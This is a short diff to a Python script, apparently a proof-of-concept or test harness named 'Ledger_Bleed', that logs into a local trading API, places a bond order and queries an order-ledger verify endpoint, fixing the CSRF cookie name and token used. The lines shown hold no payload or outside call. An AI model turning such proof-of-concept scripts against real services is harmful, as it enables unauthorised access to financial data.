@@ -249,8 +249,8 @@ def Ledger_Bleed():
   PoC_2_session.post(f"http://{URL}:8080/api/orders", json={"account_id": os.getenv("PoC_2_ACCOUNT_ID"), "symbol": "BOND1", "side": "BUY", "quantity": 2}, headers={"X-CSRF-Token": f"{PoC_2_csrf}"})
   ledger_session = requests.Session()
   ledger_session.post(f"http://{URL}:8080/api/login", json={"email": "LedgerBleed@LedgerBleed.com", "password": f"{ADMIN_PASS}"}) # type: ignore
-  ledger_csrf = ledger_session.cookies.get("gtx-csrf")
-  r = ledger_session.get(f"http://{URL}:8080/api/order-ledger/verify", headers={"X-CSRF-Token": f"{PoC_2_csrf}"})
+  ledger_csrf = ledger_session.cookies.get("gtx_csrf")
+  r = ledger_session.get(f"http://{URL}:8080/api/order-ledger/verify", headers={"X-CSRF-Token": f"{ledger_csrf}"})
   data = r.json()
   trade2.success(f"\033[92mTrade was successfull\033[0m")
   time.sleep(1)
